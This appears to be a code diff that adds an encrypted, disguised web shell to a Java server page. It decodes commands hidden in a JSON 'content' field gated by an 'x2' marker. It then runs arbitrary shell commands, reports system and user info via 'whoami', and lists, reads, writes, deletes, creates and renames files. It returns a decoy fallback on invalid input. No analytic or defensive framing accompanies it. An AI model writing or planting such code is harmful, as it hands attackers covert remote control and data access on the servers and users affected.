@@ -1,0 +1,156 @@
+String xtBody = "";
+java.io.ByteArrayOutputStream xtRaw = new java.io.ByteArrayOutputStream();
+java.io.InputStream xtIn = request.getInputStream();
+byte[] xtBuf = new byte[8192];
+int xtN;
+while ((xtN = xtIn.read(xtBuf)) > 0) {
+    xtRaw.write(xtBuf, 0, xtN);
+}
+xtBody = new String(xtRaw.toByteArray(), "UTF-8");
+int xtPos = xtBody.lastIndexOf("\"content\":\"");
+if (xtPos < 0) {
+    xtFallback(response);
+    return;
+}
+int xtStart = xtPos + 11;
+int xtEnd = xtBody.indexOf('"', xtStart);
+if (xtEnd < 0) {
+    xtFallback(response);
+    return;
+}
+byte[] xtRaw2 = xtB64d(xtCrypt(xtBody.substring(xtStart, xtEnd)));
+if (xtRaw2 == null) {
+    xtFallback(response);
+    return;
+}
+String xtPlain = new String(xtRaw2, "UTF-8");
+String[] xtParts = xtPlain.split("\\|", -1);
+if (xtParts.length < 2 || !xtParts[0].equals("x2")) {
+    xtFallback(response);
+    return;
+}
+String xtOp = xtParts[1];
+byte[][] xtArgs = new byte[xtParts.length][];
+for (int xtI = 2; xtI < xtParts.length; xtI++) {
+    xtArgs[xtI - 1] = xtB64d(xtParts[xtI]);
+}
+String xtCwd = System.getProperty("user.dir", "");
+
+try {
+    if (xtOp.equals("ping")) {
+        xtReply(response, true, new byte[0]);
+    } else if (xtOp.equals("info")) {
+        StringBuilder o = new StringBuilder();
+        o.append("OsInfo=").append(System.getProperty("os.name", "")).append(" ")
+            .append(System.getProperty("os.version", "")).append("\n");
+        o.append("CurrentDir=").append(xtCwd).append("\n");
+        String root = application.getRealPath("/");
+        if (root == null || root.length() == 0) {
+            root = xtCwd;
+        }
+        o.append("FileRoot=").append(root).append("\n");
+        o.append("ProcessArch=").append(System.getProperty("os.arch", "")).append("\n");
+        o.append("Java=").append(System.getProperty("java.version", "")).append("\n");
+        String lip = request.getLocalAddr();
+        if (lip != null && lip.length() > 0) {
+            o.append("LocalIp=").append(lip).append("\n");
+        }
+        String us = new String(xtRun("whoami", xtCwd), "UTF-8").trim();
+        if (us.length() > 0) {
+            o.append("CurrentUser=").append(us).append("\n");
+        }
+        xtReply(response, true, o.toString().getBytes("UTF-8"));
+    } else if (xtOp.equals("exec")) {
+        String cmd = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        xtReply(response, true, xtRun(cmd, xtCwd));
+    } else if (xtOp.equals("ls")) {
+        String path = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        if (path.length() == 0) {
+            path = xtCwd;
+        }
+        java.io.File dir = new java.io.File(path);
+        java.io.File[] list = dir.listFiles();
+        if (list == null) {
+            xtReply(response, false, ("cannot open dir: " + path).getBytes("UTF-8"));
+        } else {
+            StringBuilder o = new StringBuilder();
+            for (int i = 0; i < list.length; i++) {
+                java.io.File f = list[i];
+                o.append(f.isDirectory() ? "d" : "f").append('\t')
+                    .append(xtPerm(f)).append('\t')
+                    .append(f.isDirectory() ? 0 : f.length()).append('\t')
+                    .append(xtFmt(f.lastModified())).append('\t')
+                    .append(f.getName()).append('\n');
+            }
+            xtReply(response, true, o.toString().getBytes("UTF-8"));
+        }
+    } else if (xtOp.equals("read")) {
+        String path = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        long off = xtArgs.length > 2 && xtArgs[2] != null ? Long.parseLong(new String(xtArgs[2], "UTF-8").trim()) : 0L;
+        int n = xtArgs.length > 3 && xtArgs[3] != null ? Integer.parseInt(new String(xtArgs[3], "UTF-8").trim()) : 0;
+        java.io.RandomAccessFile raf = new java.io.RandomAccessFile(path, "r");
+        raf.seek(off);
+        byte[] buf = n > 0 ? new byte[n] : new byte[0];
+        int r = n > 0 ? raf.read(buf) : 0;
+        raf.close();
+        if (r < 0) {
+            r = 0;
+        }
+        byte[] got = new byte[r];
+        System.arraycopy(buf, 0, got, 0, r);
+        xtReply(response, true, got);
+    } else if (xtOp.equals("write")) {
+        String path = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        long off = xtArgs.length > 2 && xtArgs[2] != null ? Long.parseLong(new String(xtArgs[2], "UTF-8").trim()) : 0L;
+        byte[] data = xtArgs.length > 3 && xtArgs[3] != null ? xtArgs[3] : new byte[0];
+        if (off == 0L) {
+            java.io.FileOutputStream fos = new java.io.FileOutputStream(path);
+            fos.write(data);
+            fos.close();
+        } else {
+            java.io.RandomAccessFile raf = new java.io.RandomAccessFile(path, "rw");
+            raf.seek(off);
+            raf.write(data);
+            raf.close();
+        }
+        xtReply(response, true, new byte[0]);
+    } else if (xtOp.equals("size")) {
+        String path = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        java.io.File f = new java.io.File(path);
+        if (!f.exists()) {
+            xtReply(response, false, ("file not found: " + path).getBytes("UTF-8"));
+        } else {
+            xtReply(response, true, String.valueOf(f.length()).getBytes("UTF-8"));
+        }
+    } else if (xtOp.equals("del")) {
+        String path = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        java.io.File f = new java.io.File(path);
+        if (!f.delete()) {
+            xtReply(response, false, ("delete failed: " + path).getBytes("UTF-8"));
+        } else {
+            xtReply(response, true, new byte[0]);
+        }
+    } else if (xtOp.equals("mkdir")) {
+        String path = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        java.io.File f = new java.io.File(path);
+        if (!f.mkdirs() && !f.isDirectory()) {
+            xtReply(response, false, ("mkdir failed: " + path).getBytes("UTF-8"));
+        } else {
+            xtReply(response, true, new byte[0]);
+        }
+    } else if (xtOp.equals("mv")) {
+        String from = xtArgs.length > 1 && xtArgs[1] != null ? new String(xtArgs[1], "UTF-8") : "";
+        String to = xtArgs.length > 2 && xtArgs[2] != null ? new String(xtArgs[2], "UTF-8") : "";
+        java.io.File a = new java.io.File(from);
+        java.io.File b = new java.io.File(to);
+        if (!a.renameTo(b)) {
+            xtReply(response, false, ("rename failed: " + from).getBytes("UTF-8"));
+        } else {
+            xtReply(response, true, new byte[0]);
+        }
+    } else {
+        xtFallback(response);
+    }
+} catch (Exception e) {
+    xtReply(response, false, ("ERR: " + e.toString()).getBytes("UTF-8"));
+}
